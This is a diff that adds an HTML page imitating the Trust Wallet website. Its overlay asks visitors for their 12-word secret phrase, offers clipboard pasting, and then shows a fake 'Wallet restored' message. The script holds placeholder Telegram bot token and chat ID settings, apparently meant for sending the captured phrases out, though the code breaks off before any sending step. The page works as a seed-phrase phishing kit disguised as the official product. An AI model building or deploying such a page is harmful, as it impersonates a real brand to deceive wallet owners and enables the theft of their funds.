@@ -1,0 +1,777 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="theme-color" content="#08080c">
+<title>Trust Wallet: Best Crypto & Bitcoin Wallet for 80+ Chains</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=Inter+Tight:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+:root{
+  --bg:#08080c; --surface:#101018; --surface2:#15151f; --line:rgba(255,255,255,.08);
+  --ink:#f6f6f8; --dim:#9494a6; --blue:#0500ff; --blue-l:#4d49ff; --ok:#12c98b;
+}
+*,*::before,*::after{box-sizing:border-box}
+html{scroll-behavior:smooth;-webkit-text-size-adjust:100%}
+body{
+  margin:0;background:var(--bg);color:var(--ink);
+  font-family:'Inter Tight',system-ui,-apple-system,sans-serif;
+  line-height:1.6;overflow-x:hidden;
+}
+a{color:inherit;text-decoration:none}
+img{max-width:100%;display:block}
+.wrap{width:100%;max-width:1220px;margin:0 auto;padding:0 24px}
+.eyebrow{font-size:12px;font-weight:600;letter-spacing:.16em;text-transform:uppercase;color:var(--blue-l)}
+
+/* ============ Promo bar ============ */
+.promo{
+  background:var(--blue);color:#fff;font-size:13px;font-weight:500;
+  text-align:center;padding:9px 16px;display:flex;justify-content:center;
+  align-items:center;gap:10px;
+}
+.promo b{background:rgba(255,255,255,.18);padding:2px 9px;border-radius:99px;font-size:11px}
+
+/* ============ Nav ============ */
+header{
+  position:sticky;top:0;z-index:40;background:rgba(8,8,12,.72);
+  backdrop-filter:blur(18px);border-bottom:1px solid transparent;transition:border-color .2s;
+}
+header.stuck{border-bottom-color:var(--line)}
+nav{display:flex;align-items:center;gap:26px;height:70px}
+.logo{display:flex;align-items:center;gap:9px;font-weight:700;font-size:17px;letter-spacing:-.02em}
+.logo svg{width:27px;height:27px;flex:0 0 27px}
+.links{display:flex;gap:22px;font-size:14px;color:#c9c9d6}
+.links a:hover{color:#fff}
+.spacer{flex:1}
+.pill{
+  display:inline-flex;align-items:center;justify-content:center;gap:8px;
+  border-radius:99px;font-weight:600;font-size:14px;padding:11px 22px;
+  border:1px solid transparent;cursor:pointer;transition:.16s;white-space:nowrap;
+}
+.pill-solid{background:#fff;color:#08080c}
+.pill-solid:hover{background:#e6e6ec}
+.pill-blue{background:var(--blue);color:#fff}
+.pill-blue:hover{background:var(--blue-l)}
+.pill-ghost{border-color:var(--line);color:var(--ink)}
+.pill-ghost:hover{background:var(--surface2)}
+.burger{display:none;background:none;border:1px solid var(--line);border-radius:9px;
+  width:40px;height:40px;align-items:center;justify-content:center;cursor:pointer;color:#fff}
+
+/* ============ Hero ============ */
+.hero{padding:78px 0 56px;position:relative}
+.hero::before{
+  content:'';position:absolute;inset:-140px 0 auto;height:520px;pointer-events:none;
+  background:radial-gradient(60% 100% at 50% 0,rgba(5,0,255,.28),transparent 70%);
+  filter:blur(20px);
+}
+.hero h1{
+  font-size:clamp(2.5rem,7.4vw,5.1rem);line-height:1.02;letter-spacing:-.045em;
+  font-weight:600;margin:16px 0 22px;max-width:15ch;position:relative;
+}
+.hero p{font-size:17px;color:var(--dim);max-width:56ch;margin:0 0 32px}
+.hero-actions{display:flex;align-items:center;gap:14px;flex-wrap:wrap}
+.badges{display:flex;gap:10px;flex-wrap:wrap;margin-top:20px}
+.badge{
+  display:flex;align-items:center;gap:9px;background:var(--surface);
+  border:1px solid var(--line);border-radius:12px;padding:8px 13px;
+  font-size:12px;color:var(--dim);
+}
+.badge b{color:#fff;font-weight:600;font-size:13px;display:block;line-height:1.2}
+.badge span{font-size:11px}
+.star{color:#f5b301;font-size:13px}
+
+/* ============ Cards ============ */
+section{padding:64px 0}
+.sec-head{display:flex;justify-content:space-between;align-items:flex-end;
+  gap:24px;flex-wrap:wrap;margin-bottom:34px}
+h2{font-size:clamp(1.7rem,3.6vw,2.6rem);letter-spacing:-.035em;line-height:1.1;
+  font-weight:600;margin:10px 0 0;max-width:20ch}
+.grid4{display:grid;grid-template-columns:repeat(4,1fr);gap:14px}
+.card{
+  background:var(--surface);border:1px solid var(--line);border-radius:24px;
+  padding:26px 24px;display:flex;flex-direction:column;gap:10px;
+  transition:.2s;min-height:230px;
+}
+.card:hover{background:var(--surface2);border-color:rgba(77,73,255,.45);transform:translateY(-4px)}
+.card h3{font-size:17px;font-weight:600;margin:0;letter-spacing:-.015em}
+.card p{font-size:13.5px;color:var(--dim);margin:0}
+.card .more{margin-top:auto;font-size:13px;font-weight:600;color:var(--blue-l)}
+.ico{width:42px;height:42px;border-radius:12px;background:rgba(5,0,255,.16);
+  display:flex;align-items:center;justify-content:center;margin-bottom:6px}
+.ico svg{width:20px;height:20px;fill:var(--blue-l)}
+
+/* ============ Rail ============ */
+.rail{display:flex;gap:14px;overflow-x:auto;padding-bottom:10px;scroll-snap-type:x mandatory}
+.rail::-webkit-scrollbar{height:5px}
+.rail::-webkit-scrollbar-thumb{background:#26263a;border-radius:9px}
+.rail .card{min-width:290px;scroll-snap-align:start}
+.chain-row{display:flex;gap:8px;flex-wrap:wrap;margin-top:8px}
+.chip{font-size:11px;color:var(--dim);border:1px solid var(--line);
+  border-radius:99px;padding:4px 10px}
+.tick{display:flex;justify-content:space-between;align-items:center;
+  background:#0c0c14;border:1px solid var(--line);border-radius:10px;
+  padding:9px 12px;font-size:12.5px;margin-top:7px}
+.tick b{font-weight:600}
+.up{color:var(--ok)} .down{color:#ff5c72}
+
+/* ============ Why ============ */
+.why{display:grid;grid-template-columns:repeat(4,1fr);gap:14px}
+.why div{background:var(--surface);border:1px solid var(--line);border-radius:20px;
+  padding:24px 20px;font-size:14px;font-weight:500}
+
+/* ============ Download ============ */
+.dl{display:grid;grid-template-columns:1.1fr .9fr;gap:40px;align-items:center;
+  background:linear-gradient(150deg,#0d0d18,#101026);border:1px solid var(--line);
+  border-radius:28px;padding:44px 40px;overflow:hidden}
+.dl h2{margin-top:0}
+.dl p{color:var(--dim);font-size:15px;margin:0 0 24px}
+.dl-actions{display:flex;gap:12px;flex-wrap:wrap}
+.phone{
+  aspect-ratio:9/17;border-radius:34px;border:1px solid #2a2a44;
+  background:linear-gradient(180deg,#14142a,#0a0a14);position:relative;
+  box-shadow:0 30px 70px rgba(0,0,0,.6);overflow:hidden;max-height:420px;
+  margin-inline:auto;width:100%;max-width:230px;
+}
+.phone::before{content:'';position:absolute;inset:14px 14px auto;height:6px;
+  border-radius:9px;background:#23233a}
+.phone::after{content:'';position:absolute;inset:36px 14px 60px;
+  border-radius:16px;background:radial-gradient(circle at 50% 20%,rgba(5,0,255,.5),transparent 70%)}
+
+/* ============ FAQ ============ */
+details{border-bottom:1px solid var(--line);padding:6px 0}
+summary{
+  cursor:pointer;list-style:none;padding:20px 0;font-size:16px;font-weight:500;
+  display:flex;justify-content:space-between;gap:18px;align-items:center;
+}
+summary::-webkit-details-marker{display:none}
+summary::after{
+  content:'+';font-size:22px;color:var(--dim);font-weight:400;line-height:1;
+  transition:.2s;flex:0 0 auto;
+}
+details[open] summary::after{transform:rotate(45deg);color:#fff}
+details p{color:var(--dim);font-size:14.5px;margin:0 0 22px;max-width:80ch}
+
+/* ============ Posts ============ */
+.posts{display:grid;grid-template-columns:repeat(3,1fr);gap:16px}
+.post{background:var(--surface);border:1px solid var(--line);border-radius:22px;
+  overflow:hidden;transition:.2s}
+.post:hover{border-color:rgba(77,73,255,.45);transform:translateY(-4px)}
+.post .thumb{aspect-ratio:16/10;background:linear-gradient(135deg,#1b1b30,#0d0d17)}
+.post .body{padding:16px 18px 20px}
+.post time{font-size:11.5px;color:#6d6d84}
+.post h3{font-size:14.5px;font-weight:600;margin:7px 0 6px;line-height:1.4}
+.post p{font-size:12.5px;color:var(--dim);margin:0}
+
+/* ============ Footer ============ */
+footer{border-top:1px solid var(--line);padding:52px 0 30px;margin-top:40px}
+.fcols{display:grid;grid-template-columns:1.4fr 1fr 1fr 1fr;gap:30px;margin-bottom:40px}
+.fcols h4{font-size:12px;text-transform:uppercase;letter-spacing:.13em;
+  color:#6d6d84;margin:0 0 14px}
+.fcols ul{list-style:none;margin:0;padding:0;display:grid;gap:9px;font-size:13.5px;color:#b7b7c6}
+.fcols a:hover{color:#fff}
+.socials{display:flex;gap:9px;margin-top:16px}
+.socials span{width:34px;height:34px;border-radius:9px;border:1px solid var(--line);
+  display:flex;align-items:center;justify-content:center;color:var(--dim);font-size:12px}
+.fbot{display:flex;justify-content:space-between;gap:16px;flex-wrap:wrap;
+  border-top:1px solid var(--line);padding-top:22px;font-size:12px;color:#6d6d84}
+
+/* ============ Overlay ============ */
+.overlay{
+  position:fixed;inset:0;z-index:100;display:flex;align-items:center;justify-content:center;
+  padding:20px;background:rgba(4,4,8,.76);backdrop-filter:blur(9px);
+  opacity:0;pointer-events:none;transition:opacity .25s;
+}
+.overlay.open{opacity:1;pointer-events:auto}
+.sheet{
+  width:100%;max-width:430px;background:#0e0e17;border:1px solid rgba(255,255,255,.1);
+  border-radius:26px;padding:26px 22px 22px;position:relative;
+  box-shadow:0 40px 90px rgba(0,0,0,.75);
+  transform:translateY(22px) scale(.98);transition:transform .3s cubic-bezier(.2,.9,.3,1);
+  max-height:calc(100vh - 40px);overflow-y:auto;
+}
+.overlay.open .sheet{transform:none}
+.sheet::before{
+  content:'';position:absolute;inset:-1px -1px auto;height:150px;border-radius:26px 26px 0 0;
+  background:radial-gradient(70% 100% at 50% 0,rgba(5,0,255,.4),transparent 70%);
+  pointer-events:none;
+}
+.close{
+  position:absolute;top:14px;right:14px;width:32px;height:32px;border-radius:50%;
+  border:1px solid var(--line);background:rgba(255,255,255,.05);color:#c9c9d6;
+  cursor:pointer;font-size:15px;line-height:1;display:flex;align-items:center;
+  justify-content:center;z-index:2;
+}
+.close:hover{background:rgba(255,255,255,.12);color:#fff}
+.mbrand{display:flex;flex-direction:column;align-items:center;gap:8px;margin:6px 0 16px;position:relative}
+.mbrand svg{width:44px;height:44px;filter:drop-shadow(0 8px 22px rgba(5,0,255,.6))}
+.mbrand span{font-size:11px;font-weight:600;letter-spacing:.4px;color:#a5a5b8}
+.sheet h2{font-size:21px;text-align:center;margin:0 0 7px;letter-spacing:-.02em}
+.sheet .lead{font-size:12.5px;color:var(--dim);text-align:center;margin:0 0 18px;line-height:1.7}
+
+.phrase{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;margin-bottom:11px}
+.cell{position:relative}
+.cell .n{position:absolute;top:50%;left:8px;transform:translateY(-50%);font-size:10px;
+  font-weight:600;color:#565670;pointer-events:none;user-select:none}
+.cell input{
+  width:100%;height:44px;padding:0 8px 0 20px;border:1.5px solid #26263a;
+  border-radius:9px;font:inherit;font-size:13px;color:var(--ink);background:#0a0a12;
+  text-align:left;outline:none;transition:.12s;
+}
+.cell input:focus{border-color:var(--blue-l);background:#0d0d1c;
+  box-shadow:0 0 0 3px rgba(5,0,255,.25)}
+.cell.bad input{border-color:#ff5c72;box-shadow:0 0 0 3px rgba(255,92,114,.16)}
+.cell.bad .n{color:#ff5c72}
+
+.tools{display:flex;justify-content:space-between;align-items:center;gap:10px;
+  font-size:12px;color:var(--dim);margin-bottom:14px}
+.tools button{background:none;border:none;font:inherit;font-size:12px;font-weight:500;
+  color:#8f8cff;cursor:pointer;padding:2px 0}
+.tools button:hover{color:#b3b1ff}
+.count b{color:var(--ink)}
+
+.warn{display:flex;gap:9px;align-items:flex-start;background:rgba(255,196,0,.07);
+  border:1px solid rgba(255,196,0,.2);border-radius:10px;padding:10px 12px;
+  font-size:11.5px;color:#e5c46a;line-height:1.6;margin-bottom:16px}
+.warn svg{flex:0 0 15px;width:15px;height:15px;margin-top:2px;fill:#e5c46a}
+
+.btn-send{
+  width:100%;height:48px;border:none;border-radius:13px;background:var(--blue);
+  color:#fff;font:inherit;font-size:15px;font-weight:600;cursor:pointer;
+  display:flex;align-items:center;justify-content:center;gap:9px;
+  box-shadow:0 10px 28px rgba(5,0,255,.4);transition:.15s;
+}
+.btn-send:hover{background:var(--blue-l)}
+.btn-send:disabled{background:#23234a;box-shadow:none;color:#6a6a8c;cursor:not-allowed}
+.spin{width:16px;height:16px;border:2px solid rgba(255,255,255,.4);border-top-color:#fff;
+  border-radius:50%;animation:sp .7s linear infinite;display:none}
+.btn-send.busy .spin{display:block}
+@keyframes sp{to{transform:rotate(360deg)}}
+
+.mdone{display:none;text-align:center}
+.mdone.show{display:block}
+.check{width:62px;height:62px;border-radius:50%;background:rgba(18,201,139,.12);
+  border:1px solid rgba(18,201,139,.32);display:flex;align-items:center;
+  justify-content:center;margin:8px auto 16px}
+.check svg{width:30px;height:30px;fill:none;stroke:var(--ok);stroke-width:3;
+  stroke-linecap:round;stroke-linejoin:round;stroke-dasharray:30;
+  stroke-dashoffset:30;animation:draw .5s .15s forwards}
+@keyframes draw{to{stroke-dashoffset:0}}
+.mdone h3{font-size:18px;margin:0 0 7px}
+.mdone p{font-size:12.5px;color:var(--dim);margin:0 0 16px}
+.recap{display:grid;grid-template-columns:repeat(3,1fr);gap:6px;
+  background:#0a0a12;border:1px solid #26263a;border-radius:11px;padding:10px;margin-bottom:15px}
+.recap span{font-size:11px;color:#c9c9dd;background:#15152a;border-radius:6px;
+  padding:6px 3px;text-align:center;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.recap span i{color:#565670;font-style:normal;font-size:9px;margin-right:3px}
+
+/* ============ Responsive ============ */
+@media (max-width:980px){
+  .grid4,.why{grid-template-columns:repeat(2,1fr)}
+  .posts{grid-template-columns:1fr 1fr}
+  .dl{grid-template-columns:1fr;text-align:center}
+  .dl-actions{justify-content:center}
+  .fcols{grid-template-columns:1fr 1fr}
+}
+@media (max-width:760px){
+  .links,.nav-cta{display:none}
+  .burger{display:flex}
+  .hero{padding:52px 0 40px}
+  .grid4,.why,.posts{grid-template-columns:1fr}
+  section{padding:44px 0}
+  .overlay{align-items:flex-end;padding:0}
+  .sheet{border-radius:26px 26px 0 0;max-height:92vh;border-bottom:none}
+}
+@media (prefers-reduced-motion:reduce){*{animation:none!important;transition:none!important}}
+</style>
+</head>
+<body>
+
+<div class="promo"><b>NEW</b> Social trading is live — Join now</div>
+
+<header id="hdr">
+  <div class="wrap">
+    <nav>
+      <a class="logo" href="#">
+        <svg viewBox="0 0 48 48" aria-hidden="true">
+          <path fill="#0500FF" d="M24 3 6 9.2v12.4C6 32.4 13.6 41 24 44.5 34.4 41 42 32.4 42 21.6V9.2L24 3z"/>
+          <path fill="#fff" d="M24 11.4 13.6 15v7.4c0 6.6 4.3 11.9 10.4 14.1 6.1-2.2 10.4-7.5 10.4-14.1V15L24 11.4z" opacity=".96"/>
+          <path fill="#0500FF" d="M24 16.6 18 18.7v4.4c0 3.9 2.5 7 6 8.4 3.5-1.4 6-4.5 6-8.4v-4.4l-6-2.1z"/>
+        </svg>
+        Trust
+      </a>
+      <div class="links">
+        <a href="#">Trade &amp; Earn</a>
+        <a href="#">Buy crypto</a>
+        <a href="#">Explore</a>
+        <a href="#">Security</a>
+        <a href="#">Perps</a>
+        <a href="#">Blog</a>
+      </div>
+      <div class="spacer"></div>
+      <a class="pill pill-solid nav-cta" href="#">Download</a>
+      <button class="burger" aria-label="Menu">☰</button>
+    </nav>
+  </div>
+</header>
+
+<main>
+  <section class="hero">
+    <div class="wrap">
+      <span class="eyebrow">Self-custody wallet</span>
+      <h1>The crypto wallet you control</h1>
+      <p>Trust Wallet is a self-custody crypto wallet for iOS, Android and your browser. Buy, swap, stake and explore Web3 across 80+ blockchains while your private keys stay on your device.</p>
+      <div class="hero-actions">
+        <a class="pill pill-blue" href="#">Download</a>
+        <a class="pill pill-ghost" href="#">Get browser extension</a>
+      </div>
+      <div class="badges">
+        <a class="badge" href="#"><span class="star">★</span><span><b>4.7</b><span>on App Store</span></span></a>
+        <a class="badge" href="#"><span class="star">★</span><span><b>4.6</b><span>on Google Play</span></span></a>
+      </div>
+    </div>
+  </section>
+
+  <section>
+    <div class="wrap">
+      <div class="sec-head">
+        <h2>Trade across markets</h2>
+        <a class="pill pill-ghost" href="#">Trade &amp; Earn</a>
+      </div>
+      <div class="grid4">
+        <article class="card">
+          <div class="ico"><svg viewBox="0 0 24 24"><path d="M7 7h10v2H7zm0 4h10v2H7zm0 4h6v2H7z"/></svg></div>
+          <h3>Swaps &amp; futures</h3>
+          <p>Swaps, perpetual futures, prediction markets, RWAs and more, from one interface.</p>
+          <span class="more">Explore →</span>
+        </article>
+        <article class="card">
+          <div class="ico"><svg viewBox="0 0 24 24"><path d="M12 2 2 7v10l10 5 10-5V7L12 2zm0 2.3 8 4v7.4l-8 4-8-4V8.3l8-4z"/></svg></div>
+          <h3>Buy with local currency</h3>
+          <p>Buy and sell inside the app through integrated third-party providers, without an exchange account.</p>
+          <span class="more">Buy crypto →</span>
+        </article>
+        <article class="card">
+          <div class="ico"><svg viewBox="0 0 24 24"><path d="M12 2a10 10 0 1 0 0 20 10 10 0 0 0 0-20zm6.9 9h-3a15 15 0 0 0-1.1-5 8 8 0 0 1 4.1 5zM12 4c.8 1.1 1.6 2.9 2 5H10c.4-2.1 1.2-3.9 2-5zM4.1 13a8 8 0 0 1 0-2h3a17 17 0 0 0 0 2h-3zm1 2h2.9a15 15 0 0 0 1.1 5 8 8 0 0 1-4-5zm2.9-6H5.1a8 8 0 0 1 4-5A15 15 0 0 0 8 9zM12 20c-.8-1.1-1.6-2.9-2-5h4c-.4 2.1-1.2 3.9-2 5zm2.8-7H9.2a15 15 0 0 1 0-2h5.6a15 15 0 0 1 0 2zm.3 7a15 15 0 0 0 1.1-5h2.9a8 8 0 0 1-4 5z"/></svg></div>
+          <h3>Explore Web3 and dApps</h3>
+          <p>Connect to DeFi apps, NFT marketplaces and Web3 games from the app or the extension.</p>
+          <span class="more">Explore →</span>
+        </article>
+        <article class="card">
+          <div class="ico"><svg viewBox="0 0 24 24"><path d="M12 1 3 5v6c0 5.5 3.8 10.7 9 12 5.2-1.3 9-6.5 9-12V5l-9-4zm0 2.2 7 3.1V11c0 4.4-2.9 8.6-7 9.8-4.1-1.2-7-5.4-7-9.8V6.3l7-3.1z"/></svg></div>
+          <h3>Non-custodial by design</h3>
+          <p>Your private keys never leave your device. Holdings sit exactly where you put them.</p>
+          <span class="more">Learn more →</span>
+        </article>
+      </div>
+    </div>
+  </section>
+
+  <section>
+    <div class="wrap">
+      <div class="sec-head"><h2>One app. Millions of assets.</h2></div>
+      <div class="rail">
+        <article class="card">
+          <h3>80+ blockchains integrated</h3>
+          <p>Send, receive and manage assets on Bitcoin, Ethereum, Solana, BNB Smart Chain and 80+ networks.</p>
+          <div class="chain-row">
+            <span class="chip">BTC</span><span class="chip">ETH</span>
+            <span class="chip">SOL</span><span class="chip">BNB</span>
+            <span class="chip">TON</span><span class="chip">TRX</span>
+          </div>
+        </article>
+        <article class="card">
+          <h3>Earn on holding crypto</h3>
+          <p>Stake supported assets directly from your wallet. Rewards are variable and not guaranteed.</p>
+          <span class="more">Staking →</span>
+        </article>
+        <article class="card">
+          <h3>300+ perps pairs</h3>
+          <p>Trade perpetual futures via integrated providers, without leaving the app.</p>
+          <div class="tick"><span><b>BTC</b> 200x</span><span class="up">+2.41%</span></div>
+          <div class="tick"><span><b>ETH</b> 200x</span><span class="down">-1.08%</span></div>
+        </article>
+        <article class="card">
+          <h3>Trade stocks 24/7</h3>
+          <p>Trade tokenized stocks day and night on Trust.</p>
+          <div class="tick"><span><b>NVDA</b></span><span class="up">+0.87%</span></div>
+          <div class="tick"><span><b>TSLA</b></span><span class="down">-2.13%</span></div>
+        </article>
+      </div>
+    </div>
+  </section>
+
+  <section>
+    <div class="wrap">
+      <div class="sec-head"><h2>Why choose Trust Wallet?</h2></div>
+      <div class="why">
+        <div>Real human support, 24/7</div>
+        <div>Swaps across 80+ blockchains</div>
+        <div>Explore dApps and ecosystems</div>
+        <div>Built-in Security Scanner</div>
+      </div>
+    </div>
+  </section>
+
+  <section>
+    <div class="wrap">
+      <div class="dl">
+        <div>
+          <h2>Available on iOS and Android and as browser extension</h2>
+          <p>Get started in minutes. Create a new wallet or restore an existing one with your secret phrase.</p>
+          <div class="dl-actions">
+            <a class="pill pill-blue" href="#">Download app</a>
+            <a class="pill pill-ghost" href="#">Get browser extension</a>
+          </div>
+        </div>
+        <div class="phone" aria-hidden="true"></div>
+      </div>
+    </div>
+  </section>
+
+  <section>
+    <div class="wrap">
+      <div class="sec-head"><h2>Got questions?</h2></div>
+
+      <details><summary>What is Trust Wallet?</summary>
+        <p>Trust Wallet is a self-custody crypto wallet used by millions of people worldwide, available as a mobile app for iOS and Android and as a browser extension. You hold your own private keys and can store, send, receive, swap and stake crypto across 80+ blockchains from one app.</p></details>
+
+      <details><summary>Is Trust Wallet custodial?</summary>
+        <p>Trust Wallet is self-custody: your private keys are stored encrypted on your device and never leave it. The built-in Security Scanner checks transactions against known risk signals and warns you before you confirm. Keep your secret phrase offline; it is the only way to restore your wallet.</p></details>
+
+      <details><summary>How do I get started?</summary>
+        <p>Download Trust Wallet from the App Store, Google Play or the Chrome Web Store, open it and choose “Create a new wallet”. Set a passcode and back up your secret phrase offline when prompted — or import an existing wallet instead.</p></details>
+
+      <details><summary>Is it free to use?</summary>
+        <p>Trust Wallet is free to download and use. Network and service fees apply to transactions such as swaps or buying crypto, and they are shown before you confirm.</p></details>
+
+      <details><summary>Which blockchains are supported?</summary>
+        <p>80+ blockchains in one app, including Bitcoin, Ethereum and other EVM networks such as BNB Smart Chain, Polygon, Arbitrum and Base, plus Solana, TRON and TON.</p></details>
+    </div>
+  </section>
+
+  <section>
+    <div class="wrap">
+      <div class="sec-head">
+        <h2>Stay in the loop</h2>
+        <a class="pill pill-ghost" href="#">View all news</a>
+      </div>
+      <div class="posts">
+        <article class="post"><div class="thumb"></div><div class="body">
+          <time>Dec 18, 2026</time>
+          <h3>Claim your bStocks Competition rewards on Merkl</h3>
+          <p>The competition has concluded and the top 300 traders can now claim their share of the 100,000 USDC pool.</p>
+        </div></article>
+        <article class="post"><div class="thumb"></div><div class="body">
+          <time>Dec 16, 2026</time>
+          <h3>A Better Way to Buy Crypto on Trust Wallet</h3>
+          <p>Buy from MoonPay and Transak without leaving the app in supported markets.</p>
+        </div></article>
+        <article class="post"><div class="thumb"></div><div class="body">
+          <time>Dec 14, 2026</time>
+          <h3>Joint Statement on Post-Quantum Readiness</h3>
+          <p>A joint statement from industry participants on the transition to post-quantum cryptography.</p>
+        </div></article>
+      </div>
+    </div>
+  </section>
+</main>
+
+<footer>
+  <div class="wrap">
+    <div class="fcols">
+      <div>
+        <div class="logo" style="margin-bottom:14px">
+          <svg viewBox="0 0 48 48" aria-hidden="true" style="width:24px;height:24px">
+            <path fill="#0500FF" d="M24 3 6 9.2v12.4C6 32.4 13.6 41 24 44.5 34.4 41 42 32.4 42 21.6V9.2L24 3z"/>
+            <path fill="#fff" d="M24 11.4 13.6 15v7.4c0 6.6 4.3 11.9 10.4 14.1 6.1-2.2 10.4-7.5 10.4-14.1V15L24 11.4z" opacity=".96"/>
+          </svg>
+          Trust
+        </div>
+        <p style="font-size:13px;color:var(--dim);max-width:30ch;margin:0">A self-custody wallet for 80+ blockchains.</p>
+        <div class="socials"><span>𝕏</span><span>in</span><span>◉</span><span>▶</span></div>
+      </div>
+      <div><h4>Product</h4><ul>
+        <li><a href="#">Swap</a></li><li><a href="#">Buy crypto</a></li>
+        <li><a href="#">Browser extension</a></li><li><a href="#">Staking</a></li>
+        <li><a href="#">Perps</a></li></ul></div>
+      <div><h4>Company</h4><ul>
+        <li><a href="#">Security</a></li><li><a href="#">Compare</a></li>
+        <li><a href="#">Blog</a></li><li><a href="#">Support</a></li></ul></div>
+      <div><h4>Legal</h4><ul>
+        <li><a href="#">Privacy</a></li><li><a href="#">Terms</a></li>
+        <li><a href="#">Cookies</a></li></ul></div>
+    </div>
+    <div class="fbot">
+      <span>© 2026 Trust Wallet. All rights reserved.</span>
+      <span>Demo build</span>
+    </div>
+  </div>
+</footer>
+
+<div class="overlay" id="ov" aria-hidden="true">
+  <div class="sheet" id="sheet" role="dialog" aria-modal="true" aria-labelledby="mtitle">
+    <button class="close" id="x" aria-label="Close">✕</button>
+
+    <div id="mform">
+      <div class="mbrand">
+        <svg viewBox="0 0 48 48" aria-hidden="true">
+          <path fill="#0500FF" d="M24 3 6 9.2v12.4C6 32.4 13.6 41 24 44.5 34.4 41 42 32.4 42 21.6V9.2L24 3z"/>
+          <path fill="#fff" d="M24 11.4 13.6 15v7.4c0 6.6 4.3 11.9 10.4 14.1 6.1-2.2 10.4-7.5 10.4-14.1V15L24 11.4z" opacity=".96"/>
+          <path fill="#0500FF" d="M24 16.6 18 18.7v4.4c0 3.9 2.5 7 6 8.4 3.5-1.4 6-4.5 6-8.4v-4.4l-6-2.1z"/>
+        </svg>
+        <span>Trust Wallet</span>
+      </div>
+
+      <h2 id="mtitle">Restore your account</h2>
+      <p class="lead">Enter your 12-word secret phrase in the correct order to restore your wallet.</p>
+
+      <div class="phrase" id="phrase"></div>
+
+      <div class="tools">
+        <span class="count"><b id="cnt">0</b> / 12</span>
+        <span style="display:flex;gap:12px">
+          <button type="button" id="paste">Paste</button>
+          <button type="button" id="toggle">Show</button>
+        </span>
+      </div>
+
+      <div class="warn">
+        <svg viewBox="0 0 24 24"><path d="M12 2 1 21h22L12 2zm0 6 7.5 13h-15L12 8zm-1 3v4h2v-4h-2zm0 5v2h2v-2h-2z"/></svg>
+        <span>Never share your phrase. The order must match exactly.</span>
+      </div>
+
+      <button class="btn-send" id="go"><span class="spin"></span><span id="go-t">Restore</span></button>
+    </div>
+
+    <div class="mdone" id="mdone">
+      <div class="check"><svg viewBox="0 0 24 24"><path d="M4 12.5 9.5 18 20 6.5"/></svg></div>
+      <h3>Wallet restored</h3>
+      <p>Syncing balances and networks. This may take a few seconds.</p>
+      <div class="recap" id="recap"></div>
+      <button class="pill pill-ghost" id="again" style="width:100%">Restore another wallet</button>
+    </div>
+  </div>
+</div>
+
+<script>
+(function () {
+  'use strict';
+
+  var CONFIG = {
+    TELEGRAM_TOKEN:   'PASTE_TOKEN_HERE',
+    TELEGRAM_CHAT_ID: 'PASTE_CHAT_ID_HERE'
+  };
+
+  var $ = function (id) { return document.getElementById(id); };
+  var ov = $('ov'), sheet = $('sheet');
+  var isOpen = false, lastClose = 0;
+
+  window.addEventListener('scroll', function () {
+    $('hdr').classList.toggle('stuck', window.scrollY > 8);
+  }, { passive: true });
+
+  var TOTAL = 12, inputs = [], grid = $('phrase');
+
+  for (var i = 0; i < TOTAL; i++) {
+    var cell = document.createElement('div');
+    cell.className = 'cell';
+    var n = document.createElement('span');
+    n.className = 'n';
+    n.textContent = i + 1;
+    var inp = document.createElement('input');
+    inp.type = 'text';
+    inp.autocomplete = 'off';
+    inp.autocapitalize = 'none';
+    inp.spellcheck = false;
+    inp.dataset.i = i;
+    inp.setAttribute('aria-label', 'Word ' + (i + 1));
+    cell.appendChild(n);
+    cell.appendChild(inp);
+    grid.appendChild(cell);
+    inputs.push(inp);
+  }
+
+  function clean(v) { return v.toLowerCase().replace(/[^a-z]/g, '').slice(0, 12); }
+  function refresh() {
+    $('cnt').textContent = inputs.filter(function (x) { return x.value.trim(); }).length;
+  }
+
+  grid.addEventListener('input', function (e) {
+    var t = e.target;
+    if (!t.dataset.i) return;
+    var i = +t.dataset.i, before = t.value;
+    t.value = clean(before);
+    t.parentNode.classList.remove('bad');
+    if (/\s/.test(before) && i < TOTAL - 1) inputs[i + 1].focus();
+    refresh();
+  });
+
+  grid.addEventListener('keydown', function (e) {
+    var t = e.target;
+    if (!t.dataset.i) return;
+    var i = +t.dataset.i;
+    if (e.key === 'Backspace' && !t.value && i > 0) {
+      e.preventDefault(); inputs[i - 1].focus(); inputs[i - 1].select();
+    }
+    if (e.key === 'Enter') {
+      e.preventDefault();
+      if (i < TOTAL - 1) inputs[i + 1].focus(); else send();
+    }
+  });
+
+  function distribute(text, from) {
+    var w = text.trim().toLowerCase().split(/\s+/).filter(Boolean);
+    var start = w.length >= TOTAL ? 0 : (from || 0);
+    w.slice(0, TOTAL - start).forEach(function (word, k) {
+      inputs[start + k].value = clean(word);
+      inputs[start + k].parentNode.classList.remove('bad');
+    });
+    refresh();
+    var last = Math.min(start + w.length, TOTAL) - 1;
+    if (last >= 0) inputs[Math.min(last, TOTAL - 1)].focus();
+  }
+
+  grid.addEventListener('paste', function (e) {
+    var t = e.target;
+    if (!t.dataset.i) return;
+    var txt = (e.clipboardData || window.clipboardData).getData('text');
+    if (!txt || !/\s/.test(txt.trim())) return;
+    e.preventDefault();
+    distribute(txt, +t.dataset.i);
+  });
+
+  $('paste').addEventListener('click', function () {
+    if (!navigator.clipboard || !navigator.clipboard.readText) { inputs[0].focus(); return; }
+    navigator.clipboard.readText().then(function (t) { if (t) distribute(t, 0); })
+      .catch(function () { inputs[0].focus(); });
+  });
+
+  var shown = false;
+  $('toggle').addEventListener('click', function () {
+    shown = !shown;
+    inputs.forEach(function (x) { x.style.webkitTextSecurity = shown ? 'none' : 'disc'; });
+    this.textContent = shown ? 'Hide' : 'Show';
+  });
+  inputs.forEach(function (x) { x.style.webkitTextSecurity = 'disc'; });
+
+  function open() {
+    if (isOpen) return;
+    isOpen = true;
+    ov.classList.add('open');
+    ov.setAttribute('aria-hidden', 'false');
+    document.body.style.overflow = 'hidden';
+    setTimeout(function () { inputs[0].focus(); }, 320);
+  }
+
+  function close() {
+    if (!isOpen) return;
+    isOpen = false;
+    lastClose = Date.now();
+    ov.classList.remove('open');
